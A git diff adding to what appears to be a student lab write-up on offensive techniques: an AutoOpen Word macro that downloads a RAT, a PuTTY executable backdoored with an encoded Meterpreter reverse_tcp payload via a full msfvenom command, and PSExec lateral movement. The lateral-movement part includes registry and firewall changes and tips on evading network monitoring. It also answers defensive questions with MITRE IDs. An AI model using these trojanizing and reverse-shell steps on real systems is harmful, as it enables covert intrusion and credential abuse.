@@ -150,7 +150,151 @@ sessions -k 1
 <img width="387" height="70" alt="image" src="https://github.com/user-attachments/assets/dcd7e956-c7f2-462e-90fe-62b59272a793" />
 
 
+### [Video](https://drive.google.com/file/d/1x9ZZVG5GGw5qT9tab-wRuHNmU0grw43y/view?usp=sharing) with macro
+
+## Questions to answer:
+
+**1. Explain how this macro achieves code execution**
+
+The "AutoOpen" name tells Microsoft Word to automatically run it when a document is open. From there, it downloads RAT.exe from our Linux machine and then saves it to a documents folder.
+
+**2. MITRE ATT&CK technique ID**
+
+T1566.001 (Phishing via Spearphishing Attachment)
+
+**3. Why is the "AutoOpen" macro name significant?**
+
+"AutoOpen" macro name is significant because it will tell Microsoft Word to run the macro when a document is opened. This allows the malicious script to be run without having to manually run it.
+
+**4. What defensive measures can organizations implement to block macro-based attacks?**
+
+A good way to block macro-based attacks to organizations is to completely disable them across the business if they are not business critical. If they are critical to a business, another way could be to configure policies to only accept digitally signed macros using PKI certificates.
 
 
 
 
+
+
+
+
+# Part 2: Backdoor an Executable
+
+Objective: Add a backdoor to a legitimate Windows program that you’d use on a day-to-day basis , demonstrating how supply chain attacks and trojanized software can be used to maintain covert access.
+
+<img width="620" height="280" alt="image" src="https://github.com/user-attachments/assets/70cfe39b-91dd-4afe-93c4-0c0640de210e" />
+
+### 1. Download several legitimate Windows executables you would use regularly (e.g., PuTTY, WinSCP, or apps from PortableApps.com)
+
+* Download putty
+```
+wget http://the.earth.li/~sgtatham/putty/latest/x86/putty.exe
+```
+
+> 🚨Don't forget to enable ssh on Linux so it has the ability to receive through port 22🚨
+
+### 2. Locate a resource on backdooring EXE files with msfvenom to understand the technique
+
+[OffSec Resource on backdooring EXE files](https://www.offsec.com/metasploit-unleashed/backdooring-exe-files/)
+
+
+
+### 3. Use msfvenom to embed a Meterpreter payload into the executable
+
+```
+msfvenom -a x86 --platform windows -x putty.exe -k -p windows/meterpreter/reverse_tcp lhost=10.0.17.47 lport=8000 -e x86/shikata_ga_nai -i 3 -b "\x00" -f exe -o puttyX.exe
+```
+
+* With this command, msf venom injects the meterpreter payload into our executable
+
+* shikata_ga_nai encodes it three times and saves the backdoored file into our webroot directory
+
+
+<img width="1263" height="201" alt="image" src="https://github.com/user-attachments/assets/f3e2bd24-d8be-46d0-9ea9-75c5db274da9" />
+
+
+
+### 4. Set up your Metasploit listener to receive the connection
+### 5. Execute the backdoored program on your Windows 10 VM
+
+* Run
+
+```
+Invoke-WebRequest -Uri "http://10.0.17.47:8000/puttyX.exe" -OutFile "C:\Users\champuser\desktop\putty.exe"
+```
+
+* Open putty and SSH into your Linux machine
+
+<img width="653" height="282" alt="image" src="https://github.com/user-attachments/assets/804e6d10-d686-47df-8812-fc8a5c994d4d" />
+
+
+### 6. Verify that a Meterpreter session is established
+### 7. Verify that the original program still functions normally for the end user
+### 8. Kill the session and restart the listener for subsequent tasks
+
+
+## Questions to Answer:
+
+**1. How does this technique achieve persistence and evasion?**
+
+This technique achieves persistence and evasion by pretending to be a legitimate program and executing as such. Therefore, the antivirus software can't recognize it at face value. 
+
+**2. MITRE ATT&CK technique ID**
+
+T1027.009 (Embedded Payloads)
+
+**3. Why is it difficult for antivirus software to detect backdoored executables? **
+
+It's difficult for antivirus software to detect backdoored executables because they appear and function the same as normal and verified programs. Antivirus software usually looks at files but since the executable is embedded into the program, it is more difficult to detect.
+
+**4. How could an attacker distribute a backdoored executable at scale?**
+
+The easiest way for an attacker to distribute a backdoored executable is by posting it publicly, either on a public forum (social media) or a website, where people can freely download it to their devices.
+
+**5. What is the risk of using unsigned or unverified software from third-party sources?**
+
+Backdoored executables is the risk. You could download software with something malicious embedded in it if you are not already downloading a virus itself.
+
+
+
+
+
+
+
+
+
+
+# Task 3: Credential-Based Lateral Movement with PSExec
+
+Objective: Use stolen credentials with Metasploit's PSExec module to gain remote access to the target system and enumerate it using Meterpreter.
+
+<img width="618" height="345" alt="image" src="https://github.com/user-attachments/assets/9fc36acb-24fc-4980-8214-d802b7e4092d" />
+
+## 🌟 Pre-requisites
+
+1. Ensure you have valid champuser credentials for the Windows 10 VM
+
+2. Configure the Windows 10 VM to allow PSExec by adding the required registry key:
+
+```
+REG ADD HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\system /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f
+```
+
+3. Disable the Windows Firewall on the target VM for this lab exercise
+
+## Steps
+
+1. Search for and configure the PSExec module in Metasploit
+2. Set all required options (RHOST, SMBUSER, SMBPASS) and verify with show options
+3. Use a Meterpreter payload: windows/x64/meterpreter/reverse_https
+
+> Using reverse_https instead of reverse_tcp is significant because HTTPS traffic blends with normal web browsing and is less likely to be flagged by network monitoring tools. The non-default port selection demonstrates operational awareness, as port 4444 is a well-known indicator of Metasploit activity.
+
+4. Use a non-default port (not 4444) to avoid triggering common alerts
+5. Execute the module and verify the Meterpreter session is established
+6. Run getuid to confirm your user security context
+7. Execute the following enumeration commands in Meterpreter and document each:
+   * ipconfig
+   * sysinfo
+   * ps
+   * netstat -an
+   * 5 additional enumeration commands of your choice
